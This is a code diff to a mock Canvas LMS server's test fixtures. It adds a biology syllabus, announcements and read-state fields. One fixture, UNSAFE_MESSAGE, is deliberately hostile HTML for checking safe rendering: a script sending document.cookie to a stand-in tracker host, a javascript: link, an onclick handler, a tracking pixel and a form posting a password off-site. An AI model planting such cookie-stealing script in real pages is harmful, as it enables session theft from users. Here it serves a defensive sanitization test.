@@ -20,6 +20,35 @@ function at(now: Date, dayOffset: number, hour: number, minute = 0): string {
 
 const SYLLABUS_TEXT = `<h2>Course Syllabus</h2><p>${'Grading is based on exams, quizzes, labs and participation. '.repeat(8)}</p>`
 
+/** A syllabus written out in Canvas's editor, with the things the app's HTML view has to handle. */
+const RICH_SYLLABUS = [
+  '<link rel="stylesheet" href="/mobile_theme.css"><script src="/mobile_theme.js"></script>',
+  '<h2>BIO 201: Cell Biology</h2>',
+  '<p><strong>Instructor:</strong> Prof. Elena Rivera &middot; <a href="mailto:rivera@school.example.edu">rivera@school.example.edu</a><br>',
+  '<strong>Office hours:</strong> Tuesdays and Thursdays, 2&ndash;4pm, Science Hall 214</p>',
+  '<h3>Grading</h3>',
+  '<table border="1"><thead><tr><th>Category</th><th>Weight</th><th>Notes</th></tr></thead><tbody>',
+  '<tr><td>Exams</td><td>45%</td><td>Two midterms and a cumulative final</td></tr>',
+  '<tr><td>Quizzes</td><td>20%</td><td>Your lowest quiz score is dropped</td></tr>',
+  '<tr><td>Labs</td><td>25%</td><td>Reports are due a week after each lab</td></tr>',
+  '<tr><td>Participation</td><td>10%</td><td>&nbsp;</td></tr></tbody></table>',
+  '<h3>Policies</h3>',
+  '<ul><li>Late labs lose 10% a day, up to 3 days.</li><li>Missed exams need a note from the Dean of Students.</li>',
+  '<li>Academic integrity: read the <a href="https://www.example.edu/integrity" target="_blank">university policy<span class="screenreader-only">Links to an external site.</span></a>.</li></ul>',
+  '<p>Growth rates in lab 6 use <img class="equation_image" src="/equation_images/N(t)%3DN_0e%5E%7Brt%7D" alt="LaTeX: N(t)=N_0e^{rt}" data-equation-content="N(t)=N_0e^{rt}">.</p>',
+  '<blockquote><p>Bring a lab notebook to every lab. No food or drink at the benches.</p></blockquote>'
+].join('')
+
+/** An announcement with a script, a tracking image and an off-site link, for checking it shows safely (#36). */
+const UNSAFE_MESSAGE = [
+  '<p onclick="steal()">Welcome to <strong>BIO 201</strong>! Start with the reading below.</p>',
+  "<script>fetch('https://tracker.example/steal?c=' + document.cookie)</script><style>p { color: red }</style>",
+  '<img src="https://tracker.example/pixel.gif?u=42" width="1" height="1" alt="">',
+  '<p>Read <a href="https://www.example.org/cell-biology-primer" target="_blank">this primer<span class="screenreader-only">Links to an external site.</span></a>',
+  ' and <a href="javascript:alert(document.cookie)">don&rsquo;t click this</a>.</p>',
+  '<form action="https://tracker.example/form"><input name="password" value="secret"><button>Send</button></form>'
+].join('')
+
 /** A course's assignment groups, grade settings and totals, from mock-grades.json. */
 function gradeData(id: number) {
   return mockGrades.courses.find((c) => c.id === id)
@@ -242,7 +271,7 @@ function fixtures(now: Date) {
       id: 101,
       name: 'BIO 201: Cell Biology',
       course_code: 'BIO 201',
-      syllabus_body: SYLLABUS_TEXT,
+      syllabus_body: RICH_SYLLABUS,
       term: fall,
       ...gradeFields(101)
     },
@@ -470,6 +499,29 @@ function fixtures(now: Date) {
       posted_at: at(now, -20, 10),
       user_name: 'Prof. Haddad',
       message: '<p>Too old to show.</p>'
+    },
+    // Older than the dashboard's two weeks, so they only show on the course's Announcements page.
+    {
+      id: 8005,
+      title: 'Lab 6 plan and the week ahead',
+      context_code: 'course_101',
+      posted_at: at(now, -16, 8, 45),
+      user_name: 'Prof. Rivera',
+      message: [
+        '<h3>This week</h3><ol><li>Read chapter 8 before Tuesday.</li><li>Lab 6 is on Thursday:<ul><li>Bring goggles</li><li>Print the worksheet</li></ul></li></ol>',
+        '<p>Here&rsquo;s the setup for the bench:</p><p><img src="/courses/101/files/701/preview?verifier=mock" alt="Lab 6 bench setup"></p>',
+        '<p>Watch this before lab:</p><iframe src="https://www.youtube.com/embed/mock123" title="Pipetting basics" width="560" height="315"></iframe>',
+        '<p>Use this to log your readings:</p><pre>time (min)  absorbance\n0           0.00\n5           0.12</pre>'
+      ].join(''),
+      attachments: [{ id: 702, display_name: 'Lab 6 worksheet.pdf', url: '/files/702/download?verifier=mock', size: 184320 }]
+    },
+    {
+      id: 8006,
+      title: 'Welcome to BIO 201',
+      context_code: 'course_101',
+      posted_at: at(now, -30, 9),
+      user_name: 'Prof. Rivera',
+      message: UNSAFE_MESSAGE
     }
   ]
 
@@ -710,7 +762,11 @@ export function startMockCanvas(
           const sameCourse = all.filter((other) => other.context_code === a.context_code)
           return sameCourse.every((other) => other.posted_at <= a.posted_at)
         })
-        .map((a) => ({ ...a, html_url: `${origin}/courses/${a.context_code.slice(7)}/discussion_topics/${a.id}` }))
+        .map((a) => ({
+          ...a,
+          html_url: `${origin}/courses/${a.context_code.slice(7)}/discussion_topics/${a.id}`,
+          read_state: a.id === 8001 ? 'unread' : 'read'
+        }))
       return send(res, 200, items)
     }
 
